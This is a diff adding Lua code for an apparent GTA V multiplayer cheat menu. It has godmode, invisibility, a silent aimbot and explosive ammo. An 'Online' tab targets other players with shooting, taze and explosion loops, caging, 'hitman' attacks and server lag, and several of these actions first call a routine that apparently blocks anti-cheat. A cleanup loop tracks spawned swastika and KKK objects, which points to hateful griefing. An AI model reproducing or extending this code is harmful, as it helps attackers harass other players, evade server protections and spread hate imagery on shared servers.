+            LFNotify("Animation forced", LF_COLORS.green)
+            return true
+        end
+        LFNotify("Animation failed to load", LF_COLORS.red)
+        return false
+    end
+
+    function LF.BringTarget()
+        if type(Menu.ActionTPToMe) == "function" then
+            return LFRunMenuAction("ActionTPToMe", true)
+        end
+        local ped = LF.ExtraTargetPed()
+        if ped == 0 then return false end
+        local me = PlayerPedId()
+        local coords = GetOffsetFromEntityInWorldCoords(me, 0.0, 1.8, 0.0)
+        pcall(SetEntityCoords, ped, coords.x, coords.y, coords.z,
+            false, false, false, false)
+        LFNotify("Player brought", LF_COLORS.green)
+        return true
+    end
+
+    function LF.BlackHole()
+        return LFRunMenuAction("ActionBlackHole", true)
+    end
+
+    function LF.VehicleRain()
+        return LFRunMenuAction("ActionRainVehicle", true)
+    end
+
+    function LF.RamTarget()
+        return LFRunMenuAction("ActionRamPlayer", true)
+    end
+
+    function LF.CrushTarget()
+        return LFRunMenuAction("ActionCrush", true)
+    end
+
+    local function LFStartLoops()
+        if LF.loops then return end
+        LF.loops = true
+
+        O.every("lf_self", 500, function()
+            local ped = PlayerPedId()
+            if not LFIsPed(ped) then return end
+            if LF.self.god then
+                pcall(SetEntityInvincible, ped, true)
+                pcall(SetPlayerInvincible, PlayerId(), true)
+            end
+            if LF.self.invisible then
+                pcall(SetEntityVisible, ped, false, false)
+            end
+            if LF.self.stamina then
+                pcall(RestorePlayerStamina, PlayerId(), 1.0)
+            end
+            if LF.self.noRagdoll then
+                pcall(SetPedCanRagdoll, ped, false)
+                pcall(SetPedCanRagdollFromPlayerImpact, ped, false)
+            end
+            if LF.self.noCrits then
+                pcall(SetPedSuffersCriticalHits, ped, false)
+            end
+            if LF.self.waterBreath then
+                pcall(SetPedMaxTimeUnderwater, ped, 100000.0)
+            end
+        end, 0)
+
+        O.every("lf_freeze", 100, function()
+            if not LF.self.freeze then return end
+            LFFreezeNow()
+        end, 0)
+
+        O.every("lf_ammo", 250, function()
+            if not LF.infiniteAmmo and not LF.noReload then return end
+            local ped = PlayerPedId()
+            if not LFIsPed(ped) then return end
+            local weapon = GetSelectedPedWeapon(ped)
+            if not weapon or weapon == 0 or weapon == GetHashKey("WEAPON_UNARMED") then return end
+            local ok, _, maxAmmo = pcall(GetMaxAmmo, ped, weapon)
+            if not ok or type(maxAmmo) ~= "number" or maxAmmo <= 0 then return end
+            local held = GetAmmoInPedWeapon(ped, weapon) or 0
+            local clipOk, _, clip = pcall(GetAmmoInClip, ped, weapon)
+            clip = clipOk and (clip or 0) or 0
+            if type(Menu.Declare) == "function" then pcall(Menu.Declare, "hasAddedAmmo") end
+            if LF.infiniteAmmo then
+                if held < maxAmmo then pcall(SetPedAmmo, ped, weapon, maxAmmo) end
+                if clip < maxAmmo then pcall(SetAmmoInClip, ped, weapon, maxAmmo) end
+            elseif LF.noReload and clip <= 0 then
+                pcall(SetAmmoInClip, ped, weapon, maxAmmo)
+                if held < maxAmmo then pcall(SetPedAmmo, ped, weapon, maxAmmo) end
+            end
+        end, 0)
+
+        O.every("lf_impact", 100, function()
+            if not LF.explosiveAmmo then return end
+            local ped = PlayerPedId()
+            if not LFIsPed(ped) then return end
+            local ok, hit, coord = pcall(GetPedLastWeaponImpactCoord, ped)
+            if not ok or not hit or not coord then return end
+            if type(coord.x) ~= "number" or type(coord.y) ~= "number"
+                or type(coord.z) ~= "number" then return end
+            local now = GetGameTimer()
+            if LF.lastImpact and now - LF.lastImpactAt < 120 then return end
+            if LF.lastImpact then
+                local dx = coord.x - LF.lastImpact.x
+                local dy = coord.y - LF.lastImpact.y
+                local dz = coord.z - LF.lastImpact.z
+                if dx * dx + dy * dy + dz * dz < 0.0025 then return end
+            end
+            LF.lastImpact = vector3(coord.x, coord.y, coord.z)
+            LF.lastImpactAt = now
+            pcall(AddExplosion, coord.x, coord.y, coord.z, 2, 1.0, false, true, 0.0, false)
+        end, 0)
+
+        O.every("lf_aim", 80, function()
+            if not LF.aim.enabled then return end
+            local ped = PlayerPedId()
+            if not LFIsPed(ped) then return end
+            local mode = LF.items.aimMode and tonumber(LF.items.aimMode.selected) or 1
+            local trigger = false
+            if mode == 1 then
+                trigger = IsPedShooting(ped)
+            elseif mode == 2 then
+                trigger = IsControlPressed(0, 25)
+            else
+                trigger = IsControlPressed(0, 24) or IsPedShooting(ped)
+            end
+            if not trigger then return end
+            local now = GetGameTimer()
+            if now - LF.aim.lastAt < (mode == 1 and 70 or 120) then return end
+            local target = LFFindTarget()
+            if target ~= 0 and LFFireAt(target) then
+                LF.aim.lastAt = now
+            end
+        end, 0)
+
+        O.every("lf_vehicle", 500, function()
+            local veh = LFCurrentVehicle()
+
+            if LF.vehicleGod then
+                if LF.vehicleHandle ~= veh then
+                    if LF.vehicleHandle ~= 0 then LFRestoreVehicle(LF.vehicleHandle) end
+                    LF.vehicleHandle = veh
+                end
+                if veh ~= 0 then
+                    pcall(SetEntityInvincible, veh, true)
+                    pcall(SetVehicleTyresCanBurst, veh, false)
+                    pcall(SetVehicleStrong, veh, true)
+                    pcall(SetVehicleEngineCanDegrade, veh, false)
+                    pcall(SetVehicleCanBeVisiblyDamaged, veh, false)
+                    pcall(SetVehicleHasStrongAxles, veh, true)
+                end
+            end
+
+            if LF.tyres then
+                if LF.tyreHandle ~= veh then
+                    if LF.tyreHandle ~= 0 and LFIsPed(LF.tyreHandle) then
+                        pcall(SetVehicleTyresCanBurst, LF.tyreHandle, true)
+                    end
+                    LF.tyreHandle = veh
+                end
+                if veh ~= 0 then pcall(SetVehicleTyresCanBurst, veh, false) end
+            end
+
+            if LF.engineOn and veh ~= 0 then
+                pcall(SetVehicleEngineOn, veh, true, true, false)
+            end
+
+            if LF.neon then
+                if LF.neonHandle ~= veh then
+                    if LF.neonHandle ~= 0 then LFSetNeon(LF.neonHandle, false) end
+                    LF.neonHandle = veh
+                end
+                if veh ~= 0 then LFSetNeon(veh, true) end
+            end
+
+            if LF.vehicleInvisible then
+                if LF.vehicleInvisibleHandle ~= veh then
+                    if LF.vehicleInvisibleHandle ~= 0 then
+                        LFRestoreVehicleVisibility(LF.vehicleInvisibleHandle)
+                    end
+                    LF.vehicleInvisibleHandle = veh
+                end
+                if veh ~= 0 then pcall(SetEntityVisible, veh, false, false) end
+            end
+
+            if LF.easyHandling then
+                if LF.easyHandlingHandle ~= veh then
+                    if LF.easyHandlingHandle ~= 0 then
+                        LFRestoreVehicleGravity(LF.easyHandlingHandle)
+                    end
+                    LF.easyHandlingHandle = veh
+                end
+                if veh ~= 0 then pcall(SetVehicleGravityAmount, veh, 20.0) end
+            end
+
+            if LF.underwaterCar and veh ~= 0 then
+                local waterOk, inWater = pcall(IsEntityInWater, veh)
+                if waterOk and inWater then
+                    pcall(SetVehicleEngineOn, veh, true, true, false)
+                    pcall(SetPedMaxTimeUnderwater, PlayerPedId(), 100000.0)
+                    pcall(SetVehicleGravityAmount, veh, 20.0)
+                end
+            end
+        end, 0)
+
+        O.every("lf_boost", 50, function()
+            if not LF.speedBoost then return end
+            local veh = LFCurrentVehicle()
+            if veh == 0 then return end
+            local pressed = IsControlPressed(0, 21)
+            if not pressed and type(IsDisabledControlPressed) == "function" then
+                pressed = IsDisabledControlPressed(0, 21)
+            end
+            local brake = IsControlPressed(0, 36)
+            if not brake and type(IsDisabledControlPressed) == "function" then
+                brake = IsDisabledControlPressed(0, 36)
+            end
+            if pressed then
+                pcall(SetVehicleForwardSpeed, veh, 150.0)
+            elseif brake then
+                pcall(SetVehicleForwardSpeed, veh, 0.0)
+            end
+        end, 0)
+
+        O.every("lf_hitman", 900, function()
+            if not LF.hitman then return end
+            local target = LFSelectedPed()
+            if target == 0 then return end
+            local now = GetGameTimer()
+            if now - LF.lastHitman < 900 then return end
+            if LFFireAt(target) then LF.lastHitman = now end
+        end, 0)
+
+        O.every("lf_taze_loop", 900, function()
+            if not LF.tazeLoop then return end
+            local target = LFSelectedPed()
+            if target == 0 then return end
+            LFFireAt(target, GetHashKey("WEAPON_STUNGUN"), 24818, 0.0)
+        end, 0)
+
+        O.every("lf_weather", 4000, function()
+            if LF.worldBright or LF.noRain then LF.ApplyWeather() end
+        end, 0)
+
+        O.every("lf_plate", 500, function()
+            if LF.plate.enabled then LF.ApplyPlateFrame() end
+        end, 0)
+
+        O.every("lf_server_lag", 500, function()
+            LF.ServerLagTick()
+        end, 0)
+
+        O.every("lf_cleanup", 5000, function()
+            LF.CleanupHitmen()
+            LF.CleanupTracked(LF.massCageObjects)
+            LF.CleanupTracked(LF.swastikaObjects)
+            LF.CleanupTracked(LF.attachedObjects)
+            LF.CleanupTracked(LF.kkkEntities)
+            LF.CleanupTracked(LF.lagEntities)
+        end, 0)
+    end
+
+    local function LFInstallCategory()
+        local function Sep(text)
+            return { name = "", isSeparator = true, separatorText = text }
+        end
+
+        local function Toggle(name, initial, handler, targetBound)
+            local row
+            row = {
+                name = name, type = "toggle", value = initial,
+                targetBound = targetBound == true or nil,
+                onClick = function(value)
+                    local result = handler(value)
+                    if result ~= nil then row.value = result end
+                end,
+            }
+            return row
+        end
+
+        local function Action(name, handler)
+            return { name = name, type = "action", onClick = handler }
+        end
+
+        local function Selector(name, options, selected)
+            return {
+                name = name, type = "selector", options = options,
+                selected = selected or 1,
+            }
+        end
+
+        local function Slider(name, value, minValue, maxValue, step, handler)
+            local row
+            row = {
+                name = name, type = "slider", value = value,
+                min = minValue, max = maxValue, step = step,
+                onClick = function(v)
+                    row.value = v
+                    if handler then handler(v) end
+                end,
+            }
+            return row
+        end
+
+        local function Add(tab, item)
+            tab.items[#tab.items + 1] = item
+            return item
+        end
+
+        local selfTab = { name = "Self", items = {} }
+        local vehicleTab = { name = "Vehicle", items = {} }
+        local weaponTab = { name = "Weapon", items = {} }
+        local onlineTab = { name = "Online", items = {} }
+        local miscTab = { name = "Misc", items = {} }
+        local serverTab = { name = "Server", items = {} }
+
+        Add(selfTab, Sep("Survival"))
+        Add(selfTab, Toggle("Godmode", false, function(value)
+            LF.self.god = value
+            local ped = PlayerPedId()
+            if LFIsPed(ped) then
+                pcall(SetEntityInvincible, ped, value)
+                pcall(SetPlayerInvincible, PlayerId(), value)
+            end
+            LFNotify(value and "Godmode enabled" or "Godmode disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(selfTab, Toggle("Invisible", false, function(value)
+            LF.self.invisible = value
+            local ped = PlayerPedId()
+            if LFIsPed(ped) then pcall(SetEntityVisible, ped, not value, false) end
+            LFNotify(value and "Invisible enabled" or "Invisible disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(selfTab, Toggle("Infinite Stamina", false, function(value)
+            LF.self.stamina = value
+            LFNotify(value and "Infinite stamina enabled" or "Infinite stamina disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(selfTab, Toggle("No Criticals", false, function(value)
+            LF.self.noCrits = value
+            local ped = PlayerPedId()
+            if LFIsPed(ped) then pcall(SetPedSuffersCriticalHits, ped, not value) end
+            LFNotify(value and "No criticals enabled" or "No criticals disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(selfTab, Toggle("Water Breathing", false, function(value)
+            LF.self.waterBreath = value
+            local ped = PlayerPedId()
+            if LFIsPed(ped) then
+                local seconds = (value or LF.underwaterCar) and 100000.0 or 20.0
+                pcall(SetPedMaxTimeUnderwater, ped, seconds)
+            end
+            LFNotify(value and "Water breathing enabled" or "Water breathing disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(selfTab, Toggle("No Ragdoll", false, function(value)
+            LF.self.noRagdoll = value
+            local ped = PlayerPedId()
+            if LFIsPed(ped) then
+                pcall(SetPedCanRagdoll, ped, not value)
+                pcall(SetPedCanRagdollFromPlayerImpact, ped, not value)
+            end
+            LFNotify(value and "No ragdoll enabled" or "No ragdoll disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(selfTab, Toggle("Freeze Player", false, function(value)
+            local frozen = LFSetFreeze(value)
+            LFNotify(frozen and "Player frozen" or "Player unfrozen",
+                frozen and LF_COLORS.green or LF_COLORS.grey)
+            return frozen
+        end))
+        Add(selfTab, Sep("Recovery"))
+        Add(selfTab, Action("Revive", function()
+            LFRunMenuAction("ActionRevive", false)
+        end))
+        Add(selfTab, Action("Max Health", function()
+            LFRunMenuAction("ActionMaxHealth", false)
+        end))
+        Add(selfTab, Action("Max Armor", function()
+            LFRunMenuAction("ActionMaxArmor", false)
+        end))
+        Add(selfTab, Action("Clean Ped", function()
+            local ped = PlayerPedId()
+            if LFIsPed(ped) then
+                pcall(ClearPedBloodDamage, ped)
+                LFNotify("Ped cleaned", LF_COLORS.green)
+            end
+        end))
+        Add(selfTab, Action("Uncuff", function()
+            if type(UC) == "table" and type(UC.run) == "function" then
+                local ok, err = pcall(UC.run)
+                if not ok then O.log("lumia uncuff: %s", tostring(err)) end
+            else
+                LFNotify("Uncuff module unavailable", LF_COLORS.red)
+            end
+        end))
+        Add(selfTab, Action("Suicide", function()
+            local ped = PlayerPedId()
+            if LFIsPed(ped) then
+                pcall(SetEntityHealth, ped, 0)
+                LFNotify("Suicide triggered", LF_COLORS.red)
+            end
+        end))
+
+        Add(vehicleTab, Sep("Spawn"))
+        local vehSelect = Add(vehicleTab, Selector("Vehicle", LFVehicleLabels(), 1))
+        LF.items.vehSelect = vehSelect
+        LF.items.spawnDrive = Add(vehicleTab, Toggle("Spawn and Drive", false, function(value)
+            return value
+        end))
+        Add(vehicleTab, Action("Spawn Vehicle", function()
+            local entry = LF_VEHICLES[LF.items.vehSelect.selected or 1]
+            if not entry then return end
+            Citizen.CreateThread(function()
+                LFSpawnVehicle(entry[2], LF.items.spawnDrive.value == true)
+            end)
+        end))
+        Add(vehicleTab, Action("Spawn by Name", function()
+            if type(Menu.OpenInput) == "function" then
+                Menu.OpenInput("Spawn Vehicle", "Model name", function(text)
+                    local model = tostring(text or ""):gsub("%s+", "")
+                    if model ~= "" then
+                        Citizen.CreateThread(function()
+                            LFSpawnVehicle(model, LF.items.spawnDrive.value == true)
+                        end)
+                    end
+                end)
+            end
+        end))
+
+        LF.items.customCar = Add(vehicleTab, Selector("Custom Car", LF.CustomCarLabels(), 1))
+        Add(vehicleTab, Action("Scan Custom Cars", function()
+            LF.ScanCustomCars()
+        end))
+        Add(vehicleTab, Action("Spawn Custom Car", function()
+            LF.SpawnCustomCar()
+        end))
+
+        Add(vehicleTab, Sep("Plate"))
+        Add(vehicleTab, Toggle("Kewl Plate", false, function(value)
+            return LF.SetPlateAnimation(value)
+        end))
+        Add(vehicleTab, Action("Set Plate Text", function()
+            LF.InputChain({
+                { "Plate Text", "Base text for the animation" },
+            }, function(values)
+                LF.SetPlateBase(values[1])
+            end)
+        end))
+
+        Add(vehicleTab, Sep("Protection"))
+        Add(vehicleTab, Toggle("Vehicle Godmode", false, function(value)
+            LF.vehicleGod = value
+            local veh = LFCurrentVehicle()
+            if value then
+                if veh ~= 0 then LF.vehicleHandle = veh end
+            else
+                LFRestoreVehicle(LF.vehicleHandle)
+                if veh ~= 0 and veh ~= LF.vehicleHandle then LFRestoreVehicle(veh) end
+                LF.vehicleHandle = 0
+            end
+            LFNotify(value and "Vehicle godmode enabled" or "Vehicle godmode disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(vehicleTab, Toggle("Bulletproof Tyres", false, function(value)
+            LF.tyres = value
+            local veh = LFCurrentVehicle()
+            if value then
+                if veh ~= 0 then
+                    LF.tyreHandle = veh
+                    pcall(SetVehicleTyresCanBurst, veh, false)
+                end
+            else
+                if LF.tyreHandle ~= 0 and LFIsPed(LF.tyreHandle) then
+                    pcall(SetVehicleTyresCanBurst, LF.tyreHandle, true)
+                end
+                if veh ~= 0 then pcall(SetVehicleTyresCanBurst, veh, true) end
+                LF.tyreHandle = 0
+            end
+            LFNotify(value and "Bulletproof tyres enabled" or "Bulletproof tyres disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(vehicleTab, Toggle("Engine Always On", false, function(value)
+            LF.engineOn = value
+            LFNotify(value and "Engine hold enabled" or "Engine hold disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(vehicleTab, Toggle("Vehicle Invisible", false, function(value)
+            LF.vehicleInvisible = value
+            local veh = LFCurrentVehicle()
+            if value then
+                if veh ~= 0 then
+                    LF.vehicleInvisibleHandle = veh
+                    pcall(SetEntityVisible, veh, false, false)
+                end
+            else
+                LFRestoreVehicleVisibility(LF.vehicleInvisibleHandle)
+                if veh ~= 0 and veh ~= LF.vehicleInvisibleHandle then
+                    LFRestoreVehicleVisibility(veh)
+                end
+                LF.vehicleInvisibleHandle = 0
+            end
+            LFNotify(value and "Vehicle invisible enabled" or "Vehicle invisible disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(vehicleTab, Toggle("Easy Handling", false, function(value)
+            LF.easyHandling = value
+            local veh = LFCurrentVehicle()
+            if value then
+                if veh ~= 0 then
+                    LF.easyHandlingHandle = veh
+                    pcall(SetVehicleGravityAmount, veh, 20.0)
+                end
+            else
+                LFRestoreVehicleGravity(LF.easyHandlingHandle)
+                if veh ~= 0 and veh ~= LF.easyHandlingHandle then
+                    LFRestoreVehicleGravity(veh)
+                end
+                LF.easyHandlingHandle = 0
+            end
+            LFNotify(value and "Easy handling enabled" or "Easy handling disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(vehicleTab, Toggle("Speed Boost", false, function(value)
+            LF.speedBoost = value
+            LFNotify(value and "Speed boost enabled (Shift / Ctrl)" or "Speed boost disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(vehicleTab, Toggle("Underwater Car", false, function(value)
+            LF.underwaterCar = value
+            if not value and not LF.self.waterBreath then
+                local veh = LFCurrentVehicle()
+                if veh ~= 0 then pcall(SetPedMaxTimeUnderwater, PlayerPedId(), 20.0) end
+            end
+            LFNotify(value and "Underwater car enabled" or "Underwater car disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(vehicleTab, Sep("Quick Actions"))
+        Add(vehicleTab, Action("Repair Vehicle", function()
+            local veh = LFCurrentVehicle()
+            if veh ~= 0 and LFRepairVehicle(veh) then
+                LFNotify("Vehicle repaired", LF_COLORS.green)
+            else
+                LFNotify("Enter a vehicle", LF_COLORS.blue)
+            end
+        end))
+        Add(vehicleTab, Action("Clean Vehicle", function()
+            local veh = LFCurrentVehicle()
+            if veh ~= 0 then
+                pcall(SetVehicleDirtLevel, veh, 0.0)
+                LFNotify("Vehicle cleaned", LF_COLORS.green)
+            end
+        end))
+        Add(vehicleTab, Action("Flip Vehicle", function()
+            local veh = LFCurrentVehicle()
+            if veh ~= 0 then
+                pcall(SetVehicleOnGroundProperly, veh)
+                LFNotify("Vehicle flipped", LF_COLORS.green)
+            end
+        end))
+        Add(vehicleTab, Action("Unlock Vehicle", function()
+            local veh = LFCurrentVehicle()
+            if veh ~= 0 then
+                pcall(SetVehicleDoorsLocked, veh, 1)
+                pcall(SetVehicleDoorsLockedForAllPlayers, veh, false)
+                LFNotify("Vehicle unlocked", LF_COLORS.green)
+            end
+        end))
+        Add(vehicleTab, Action("Delete Vehicle", function()
+            local veh = LFCurrentVehicle()
+            if veh ~= 0 then
+                pcall(SetEntityAsMissionEntity, veh, true, true)
+                pcall(DeleteVehicle, veh)
+                LFNotify("Vehicle deleted", LF_COLORS.red)
+            end
+        end))
+        Add(vehicleTab, Action("Change Plate", function()
+            LFRunMenuAction("ActionChangePlate", false)
+        end))
+
+        Add(vehicleTab, Sep("LSC Tuning"))
+        LF.items.lscCategory = Add(vehicleTab, Selector("Category", LFModLabels(), 1))
+        LF.items.lscMod = Add(vehicleTab, Slider("Mod Index", 0, 0, 200, 1))
+        Add(vehicleTab, Action("Apply Mod", LFApplyMod))
+        Add(vehicleTab, Action("Random Mod", LFRandomMod))
+        Add(vehicleTab, Action("Remove Mod", LFClearMod))
+        Add(vehicleTab, Action("Max Performance", LFMaxPerformance))
+        LF.items.customTires = Add(vehicleTab, Toggle("Custom Tires", false, function(value)
+            return value
+        end))
+        Add(vehicleTab, Toggle("Turbo", false, function(value)
+            return LFToggleVehicleMod(18, value) and value or false
+        end))
+        Add(vehicleTab, Toggle("Xenon Lights", false, function(value)
+            return LFToggleVehicleMod(22, value) and value or false
+        end))
+        Add(vehicleTab, Sep("Paint and Glass"))
+        LF.items.paintPrimary = Add(vehicleTab, Selector("Primary Color", LFPaintLabels(), 1))
+        LF.items.paintSecondary = Add(vehicleTab, Selector("Secondary Color", LFPaintLabels(), 1))
+        Add(vehicleTab, Action("Apply Paint", LFApplyPaint))
+        LF.items.tint = Add(vehicleTab, Selector("Window Tint", LFTintLabels(), 1))
+        Add(vehicleTab, Action("Apply Tint", LFApplyTint))
+        LF.items.wheelType = Add(vehicleTab, Selector("Wheel Type", LFWheelLabels(), 1))
+        Add(vehicleTab, Action("Apply Wheels", LFApplyWheels))
+        LF.items.neonColour = Add(vehicleTab, Selector("Neon Color", LFNeonLabels(), 1))
+        Add(vehicleTab, Action("Apply Neon Color", LFApplyNeonColour))
+        Add(vehicleTab, Toggle("Neon Lights", false, function(value)
+            LF.neon = value
+            local veh = LFCurrentVehicle()
+            if value then
+                if veh ~= 0 then LF.neonHandle = veh end
+                if veh ~= 0 then LFSetNeon(veh, true) end
+            else
+                if LF.neonHandle ~= 0 and LFIsPed(LF.neonHandle) then
+                    LFSetNeon(LF.neonHandle, false)
+                end
+                if veh ~= 0 then LFSetNeon(veh, false) end
+                LF.neonHandle = 0
+            end
+            LFNotify(value and "Neon enabled" or "Neon disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+
+        Add(weaponTab, Sep("Aimbot"))
+        Add(weaponTab, Toggle("Aimbot", false, function(value)
+            LF.aim.enabled = value
+            LFNotify(value and "Aimbot enabled" or "Aimbot disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        LF.items.aimMode = Add(weaponTab, Selector("Mode", { "Silent", "Trigger", "Auto" }, 1))
+        LF.items.aimFov = Add(weaponTab, Slider("FOV", 35, 5, 120, 1, function(value)
+            LF.aim.fov = value
+        end))
+        LF.items.aimDist = Add(weaponTab, Slider("Max Distance", 250, 50, 500, 10, function(value)
+            LF.aim.dist = value
+        end))
+        LF.items.aimBone = Add(weaponTab, Selector("Aim Bone", { "Head", "Neck", "Chest", "Pelvis" }, 1))
+        Add(weaponTab, Toggle("Visible Only", true, function(value)
+            LF.aim.visible = value
+            return value
+        end))
+        Add(weaponTab, Toggle("Target Players", true, function(value)
+            LF.aim.targetPlayers = value
+            return value
+        end))
+        Add(weaponTab, Toggle("Target NPCs", false, function(value)
+            LF.aim.targetPeds = value
+            return value
+        end))
+        Add(weaponTab, Sep("Weapons"))
+        LF.items.weaponSelect = Add(weaponTab, Selector("Weapon", LFWeaponLabels(), 1))
+        Add(weaponTab, Action("Give Weapon", function()
+            local entry = LF_WEAPONS[LF.items.weaponSelect.selected or 1]
+            local ped = PlayerPedId()
+            if not entry or not LFIsPed(ped) then return end
+            local hash = GetHashKey(entry[2])
+            pcall(GiveWeaponToPed, ped, hash, 250, false, true)
+            pcall(SetPedAmmo, ped, hash, 250)
+            pcall(SetCurrentPedWeapon, ped, hash, true)
+            LFNotify("Gave " .. entry[1], LF_COLORS.green)
+        end))
+        Add(weaponTab, Action("Give All Weapons", function()
+            local ped = PlayerPedId()
+            if not LFIsPed(ped) then return end
+            for i = 1, #LF_WEAPONS do
+                local hash = GetHashKey(LF_WEAPONS[i][2])
+                pcall(GiveWeaponToPed, ped, hash, 250, false, true)
+            end
+            LFNotify("All weapons given", LF_COLORS.green)
+        end))
+        Add(weaponTab, Toggle("Explosive Ammo", false, function(value)
+            LF.explosiveAmmo = value
+            if value then
+                local ok, _, coord = pcall(GetPedLastWeaponImpactCoord, PlayerPedId())
+                LF.lastImpact = (ok and coord) and vector3(coord.x, coord.y, coord.z) or nil
+                LF.lastImpactAt = GetGameTimer()
+            else
+                LF.lastImpact = nil
+            end
+            LFNotify(value and "Explosive ammo enabled" or "Explosive ammo disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(weaponTab, Toggle("Infinite Ammo", false, function(value)
+            LF.infiniteAmmo = value
+            local ped = PlayerPedId()
+            if LFIsPed(ped) then pcall(SetPedInfiniteAmmoClip, ped, value) end
+            LFNotify(value and "Infinite ammo enabled" or "Infinite ammo disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(weaponTab, Toggle("No Reload", false, function(value)
+            LF.noReload = value
+            LFNotify(value and "No reload enabled" or "No reload disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end))
+        Add(weaponTab, Action("Refill Ammo", function()
+            LFRefillAmmo()
+            LFNotify("Ammo refilled", LF_COLORS.green)
+        end))
+        Add(weaponTab, Action("Give All Attachments", function()
+            if type(Menu.GiveWeaponComponents) == "function" then
+                local ok, err = pcall(Menu.GiveWeaponComponents, {
+                    "COMPONENT_AT_AR_SUPP_02", "COMPONENT_AT_PI_SUPP_02",
+                    "COMPONENT_AT_SR_SUPP", "COMPONENT_AT_AR_SUPP",
+                    "COMPONENT_AT_PI_SUPP", "COMPONENT_AT_AR_FLSH",
+                    "COMPONENT_AT_PI_FLSH", "COMPONENT_AT_AR_AFGRIP",
+                    "COMPONENT_AT_SCOPE_SMALL", "COMPONENT_AT_SCOPE_MEDIUM",
+                    "COMPONENT_AT_SCOPE_LARGE", "COMPONENT_AT_SCOPE_MAX",
+                    "COMPONENT_AT_SCOPE_MACRO", "COMPONENT_AT_SCOPE_NV",
+                    "COMPONENT_AT_SCOPE_THERMAL",
+                })
+                if ok then
+                    LFNotify("Attachments applied", LF_COLORS.green)
+                else
+                    O.log("lumia attachments: %s", tostring(err))
+                    LFNotify("Attachments failed", LF_COLORS.red)
+                end
+            else
+                LFNotify("Attachment helper unavailable", LF_COLORS.red)
+            end
+        end))
+
+        Add(onlineTab, Sep("Selected Player"))
+        Add(onlineTab, Action("Shoot Selected", function()
+            local target = LFSelectedPed()
+            if target == 0 then
+                LFNotify("Select a player in Online > Player List", LF_COLORS.blue)
+                return
+            end
+            LFArmBlockAC(3000)
+            if LFFireAt(target) then LFNotify("Shot sent", LF_COLORS.green) end
+        end))
+        Add(onlineTab, Action("Taze Selected", function()
+            local target = LFSelectedPed()
+            if target == 0 then
+                LFNotify("Select a player in Online > Player List", LF_COLORS.blue)
+                return
+            end
+            LFArmBlockAC(3000)
+            if LFFireAt(target, GetHashKey("WEAPON_STUNGUN"), 24818, 0.0) then
+                LFNotify("Taze sent", LF_COLORS.green)
+            end
+        end))
+        Add(onlineTab, Action("Waypoint Selected", function()
+            local target = LFSelectedPed()
+            if target == 0 then
+                LFNotify("Select a player in Online > Player List", LF_COLORS.blue)
+                return
+            end
+            local c = GetEntityCoords(target)
+            local ok = pcall(SetNewWaypoint, c.x, c.y)
+            LFNotify(ok and "Waypoint set" or "Waypoint failed",
+                ok and LF_COLORS.green or LF_COLORS.red)
+        end))
+        LF.items.tazeLoop = Add(onlineTab, Toggle("Taze Loop", false, function(value)
+            if value and LFSelectedPed() == 0 then
+                LFNotify("Select a player in Online > Player List", LF_COLORS.blue)
+                return false
+            end
+            LF.tazeLoop = value
+            LFNotify(value and "Taze loop enabled" or "Taze loop disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end, true))
+        Add(onlineTab, Action("Explode Selected", function()
+            local target = LFSelectedPed()
+            if target == 0 then
+                LFNotify("Select a player in Online > Player List", LF_COLORS.blue)
+                return
+            end
+            local c = GetEntityCoords(target)
+            pcall(AddExplosion, c.x, c.y, c.z + 0.2, 7, 1.0, true, false, 1.0)
+            LFNotify("Explosion sent", LF_COLORS.red)
+        end))
+        Add(onlineTab, Action("Ragdoll Selected", function()
+            LFRunMenuAction("ActionRagdoll", true)
+        end))
+        Add(onlineTab, Action("Cage Selected", function()
+            LFRunMenuAction("ActionCagePlayer", true)
+        end))
+        Add(onlineTab, Action("Launch Selected", function()
+            LFRunMenuAction("ActionLaunch", true, 1)
+        end))
+        Add(onlineTab, Action("Bug Selected", function()
+            LFRunMenuAction("ActionBugPlayer", true)
+        end))
+        LF.items.hitman = Add(onlineTab, Toggle("Hitman Loop", false, function(value)
+            if value and LFSelectedPed() == 0 then
+                LFNotify("Select a player in Online > Player List", LF_COLORS.blue)
+                return false
+            end
+            LF.hitman = value
+            LF.lastHitman = 0
+            LFNotify(value and "Hitman enabled" or "Hitman disabled",
+                value and LF_COLORS.green or LF_COLORS.grey)
+            return value
+        end, true))
+        LF.items.explosionLoop = Add(onlineTab, Toggle("Explosion Loop", false, function(value)
+            if value and LFSelectedPed() == 0 then
+                LFNotify("Select a player in Online > Player List", LF_COLORS.blue)
+                return false
+            end
+            if type(Menu.ActionExplosionLoop) == "function" then
+                pcall(Menu.ActionExplosionLoop, value)
+            end
+            return value
+        end, true))
+        Add(onlineTab, Sep("Selected Player Tools"))
+        Add(onlineTab, Action("Lag Selected", function()
+            local target = LFSelectedPed()
+            if target == 0 then
+                LFNotify("Select a player in Online > Player List", LF_COLORS.blue)
+                return
+            end
+            LF.LagPed(target)
+        end))
+        Add(onlineTab, Action("Give Weapon to Selected", function()
+            LF.GiveWeaponToSelected(false)
+        end))
+        Add(onlineTab, Action("Give All Weapons to Selected", function()
+            LF.GiveWeaponToSelected(true)
+        end))
